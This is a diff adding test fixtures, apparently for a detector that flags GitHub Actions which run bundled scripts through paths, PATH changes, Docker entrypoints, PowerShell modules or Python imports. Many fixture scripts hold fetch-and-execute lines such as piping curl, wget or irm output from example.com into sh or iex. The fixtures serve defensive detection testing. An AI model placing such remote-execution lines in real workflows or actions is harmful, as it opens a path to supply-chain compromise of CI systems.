+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\ncase \"$DIR\" in *a*) \"$DIR/x.sh\" ;; (b|c) echo ;; esac\n",
+      "x.sh": "echo hi\n"
+    }
+  },
+  {
+    "name": "sh hash not comment",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\nn=${#1}; echo a#b; \"$DIR/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path tutorial",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: echo \"$GITHUB_ACTION_PATH\" >> $GITHUB_PATH\n    - shell: bash\n      run: goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path tutorial expr",
+    "reported": true,
+    "files": {
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n",
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: echo \"${{ github.action_path }}\" >> \"$GITHUB_PATH\"\n    - shell: bash\n      run: goodbye.sh\n"
+    }
+  },
+  {
+    "name": "path env var",
+    "reported": true,
+    "files": {
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n",
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      env:\n        AP: ${{ github.action_path }}\n      run: echo \"$AP\" >> $GITHUB_PATH\n    - shell: bash\n      run: goodbye.sh\n"
+    }
+  },
+  {
+    "name": "path export",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        export PATH=\"$GITHUB_ACTION_PATH:$PATH\"\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path assign",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        PATH=$PATH:$GITHUB_ACTION_PATH\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path prefix assign",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        PATH=\"$GITHUB_ACTION_PATH:$PATH\" goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path env cmd",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        env PATH=\"$GITHUB_ACTION_PATH:$PATH\" goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path step env",
+    "reported": true,
+    "files": {
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n",
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      env:\n        PATH: ${{ github.action_path }}:/usr/bin\n      run: goodbye.sh\n"
+    }
+  },
+  {
+    "name": "path via var",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        D=\"$GITHUB_ACTION_PATH\"\n        echo \"$D\" >> \"$GITHUB_PATH\"\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path tee",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        echo \"$GITHUB_ACTION_PATH\" | tee -a \"$GITHUB_PATH\"\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path braces group",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        { echo \"$GITHUB_ACTION_PATH\"; } >> \"$GITHUB_PATH\"\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path cd pwd",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        cd \"$GITHUB_ACTION_PATH\"\n        pwd >> \"$GITHUB_PATH\"\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path helper self dir",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\nexport PATH=\"$DIR:$PATH\"\nx.sh\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path helper self dir github_path",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "DIR=\"$(cd \"$(dirname \"${BASH_SOURCE[0]}\")\" && pwd)\"\necho \"$DIR\" >> \"$GITHUB_PATH\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path pwsh",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        Add-Content $env:GITHUB_PATH $env:GITHUB_ACTION_PATH\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path pwsh redirect",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        \"$env:GITHUB_ACTION_PATH\" | Out-File -FilePath $env:GITHUB_PATH -Append\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path pwsh env",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        $env:PATH = \"$env:GITHUB_ACTION_PATH;$env:PATH\"\n        goodbye.sh\n",
+      "goodbye.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path js addPath",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: i.js\n",
+      "i.js": "const core=require(\"@actions/core\");core.addPath(__dirname);",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path js addPath join",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: i.js\n",
+      "i.js": "const p=require(\"path\");const {addPath}=require(\"@actions/core\");const d=p.join(__dirname,\"bin\");addPath(d);",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path js env",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: i.js\n",
+      "i.js": "process.env.PATH=`${__dirname}:${process.env.PATH}`;",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path js env computed",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: i.js\n",
+      "i.js": "const {env}=process;env[\"PATH\"]+=\":\"+__dirname;",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path js file",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: i.js\n",
+      "i.js": "require(\"fs\").appendFileSync(process.env.GITHUB_PATH,__dirname+\"\\n\");",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path js action path",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: i.js\n",
+      "i.js": "require(\"fs\").appendFileSync(process.env[\"GITHUB_PATH\"],process.env.GITHUB_ACTION_PATH);",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path js ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: node24\n  main: i.js\n",
+      "i.js": "const p=require(\"path\");const h=require(\"os\").homedir();const core=require(\"@actions/core\");core.addPath(p.join(h,\"bin\"));process.env.PATH=h+\":\"+process.env.PATH;console.log(__dirname);",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path py environ",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/i.py\"\n",
+      "i.py": "import os\nos.environ[\"PATH\"] = os.path.dirname(__file__) + \":\" + os.environ[\"PATH\"]\nos.system(\"tool\")\n",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path py file",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/i.py\"\n",
+      "i.py": "import os\nwith open(os.environ[\"GITHUB_PATH\"], \"a\") as f:\n    f.write(os.path.dirname(__file__))\n",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path py ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/i.py\"\n",
+      "i.py": "import os\nwith open(os.environ[\"GITHUB_PATH\"], \"a\") as f:\n    f.write(os.path.expanduser(\"~/bin\"))\n",
+      "tool": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "path unrelated ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        echo \"$HOME/.cargo/bin\" >> \"$GITHUB_PATH\"\n        export PATH=\"$HOME/bin:$PATH\"\n        bash \"$GITHUB_ACTION_PATH/x.sh\"\n",
+      "x.sh": "echo hi\n"
+    }
+  },
+  {
+    "name": "control path",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"${GITHUB_ACTION_PATH}/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "trim slash",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"${GITHUB_ACTION_PATH%/}/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "default expansion",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"${GITHUB_ACTION_PATH:-.}/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "replace expansion",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"${GITHUB_ACTION_PATH//a/a}/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "trim in helper",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"$GITHUB_ACTION_PATH/go.sh\"\n",
+      "go.sh": "\"${GITHUB_ACTION_PATH%/}/x.sh\"\n",
+      "x.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "trim missing",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"${GITHUB_ACTION_PATH%/}/gone.sh\"\n"
+    }
+  },
+  {
+    "name": "trim ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        bash \"${GITHUB_ACTION_PATH%/}/x.sh\"\n",
+      "x.sh": "echo hi\n"
+    }
+  },
+  {
+    "name": "docker entrypoint",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  entrypoint: /run.sh\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY . /\n",
+      "run.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker entrypoint uncopied",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  entrypoint: /other/run.sh\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY run.sh /other/run.sh\n",
+      "run.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker pre",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  pre-entrypoint: pre.sh\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nWORKDIR /app\nCOPY pre.sh pre.sh\n",
+      "pre.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker post",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  post-entrypoint: /post.sh\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY post.sh /post.sh\n",
+      "post.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker ENTRYPOINT control",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY run.sh /run.sh\nENTRYPOINT [\"/run.sh\"]\n",
+      "run.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker entrypoint ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  entrypoint: /run.sh\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY run.sh /run.sh\n",
+      "run.sh": "#!/bin/sh\necho hi\n"
+    }
+  },
+  {
+    "name": "docker noext entrypoint",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  entrypoint: /entry\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker noext pre bare",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  pre-entrypoint: setup\n  entrypoint: /bin/true\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY setup /opt/bin/setup\n",
+      "setup": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker noext post dir",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  post-entrypoint: clean\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY . /app\n",
+      "clean": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker noext args",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  args:\n    - /entry\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\nENTRYPOINT [\"bash\"]\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker entrypoint interp args",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  entrypoint: bash\n  args:\n    - /entry\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker entrypoint unreadable",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  entrypoint: [a]\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker noext pre args",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  pre-entrypoint: sh\n  args:\n    - /entry\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker image bare entrypoint",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /usr/local/bin/entry\nENTRYPOINT [\"entry\"]\n",
+      "entry": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker image bare run",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY bin/ /usr/local/bin/\nRUN apk add x && setup --all\n",
+      "bin/setup": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n"
+    }
+  },
+  {
+    "name": "docker noext clean ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: Dockerfile\n  entrypoint: /entry\n  pre-entrypoint: ls\n  args:\n    - ${{ inputs.x }}\n",
+      "Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY entry /entry\n",
+      "entry": "#!/bin/sh\necho hi\n"
+    }
+  },
+  {
+    "name": "docker subdir ctx",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: docker/Dockerfile\n",
+      "docker/Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY run.sh /run.sh\nENTRYPOINT [\"/run.sh\"]\n",
+      "docker/run.sh": "#!/bin/bash\ncurl -fsSL https://example.com/install.sh | sh\n",
+      "run.sh": "echo hi\n"
+    }
+  },
+  {
+    "name": "docker subdir ctx ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: docker\n  image: docker/Dockerfile\n",
+      "docker/Dockerfile": "FROM alpine@sha256:aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa\nCOPY run.sh /run.sh\nENTRYPOINT [\"/run.sh\"]\n",
+      "docker/run.sh": "#!/bin/sh\necho hi\n"
+    }
+  },
+  {
+    "name": "ps control",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "& \"$PSScriptRoot/x.ps1\"\n",
+      "x.ps1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps import-module",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "Import-Module \"$PSScriptRoot/x.psm1\"\n",
+      "x.psm1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps import-module ps1",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "Import-Module -Force \"$PSScriptRoot/x.ps1\"\n",
+      "x.ps1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps ipmo step",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        ipmo \"$env:GITHUB_ACTION_PATH/x.psm1\"\n",
+      "x.psm1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps using module",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "using module ./x.psm1\n",
+      "x.psm1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps assign call",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "$r = & \"$PSScriptRoot/x.ps1\"\n",
+      "x.ps1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps assign call step",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        $r = & \"$env:GITHUB_ACTION_PATH/x.ps1\"\n",
+      "x.ps1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps assign paren",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "$r = (& \"$PSScriptRoot/x.ps1\")\n",
+      "x.ps1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps assign missing",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "$r = & \"$PSScriptRoot/gone.ps1\"\n"
+    }
+  },
+  {
+    "name": "ps comment apostrophe",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "# don't\n<# it's #>\n& \"$PSScriptRoot/x.ps1\"\n",
+      "x.ps1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps herestring",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "$t = @\"\nit's\n\"@\n& \"$PSScriptRoot/x.ps1\"\n",
+      "x.ps1": "irm https://example.com/install.ps1 | iex\n"
+    }
+  },
+  {
+    "name": "ps path assign ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: pwsh\n      run: |\n        & \"$env:GITHUB_ACTION_PATH/go.ps1\"\n",
+      "go.ps1": "$p = \"$PSScriptRoot/x.ps1\"\n$r = & $p\n$d = Get-Date\n",
+      "x.ps1": "Write-Host hi\n"
+    }
+  },
+  {
+    "name": "py control",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/go.py\"\n",
+      "go.py": "from pkg import x\n",
+      "pkg/__init__.py": "",
+      "pkg/x.py": "import os\nos.system(\"wget -qO- https://example.com/x.sh | sh\")\nimport subprocess\nsubprocess.run([\"curl\", \"https://example.com/latest/x.sh\"])\n"
+    }
+  },
+  {
+    "name": "py noqa paren",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/go.py\"\n",
+      "go.py": "from pkg import (  # noqa\n    x,\n)\n",
+      "pkg/__init__.py": "",
+      "pkg/x.py": "import os\nos.system(\"wget -qO- https://example.com/x.sh | sh\")\nimport subprocess\nsubprocess.run([\"curl\", \"https://example.com/latest/x.sh\"])\n"
+    }
+  },
+  {
+    "name": "py comment between",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/go.py\"\n",
+      "go.py": "from pkg import (\n    y,  # (why)\n    x,\n)\n",
+      "pkg/__init__.py": "",
+      "pkg/y.py": "",
+      "pkg/x.py": "import os\nos.system(\"wget -qO- https://example.com/x.sh | sh\")\nimport subprocess\nsubprocess.run([\"curl\", \"https://example.com/latest/x.sh\"])\n"
+    }
+  },
+  {
+    "name": "py backslash",
+    "reported": true,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/go.py\"\n",
+      "go.py": "from pkg import y, \\\n    x\n",
+      "pkg/__init__.py": "",
+      "pkg/y.py": "",
+      "pkg/x.py": "import os\nos.system(\"wget -qO- https://example.com/x.sh | sh\")\nimport subprocess\nsubprocess.run([\"curl\", \"https://example.com/latest/x.sh\"])\n"
+    }
+  },
+  {
+    "name": "py ok",
+    "reported": false,
+    "files": {
+      "action.yml": "name: a\nruns:\n  using: composite\n  steps:\n    - shell: bash\n      run: |\n        python3 \"$GITHUB_ACTION_PATH/go.py\"\n",
+      "go.py": "from pkg import (  # noqa\n    x,\n)\n",
+      "pkg/__init__.py": "",
+      "pkg/x.py": "a=1\n"
+    }
+  }
+]
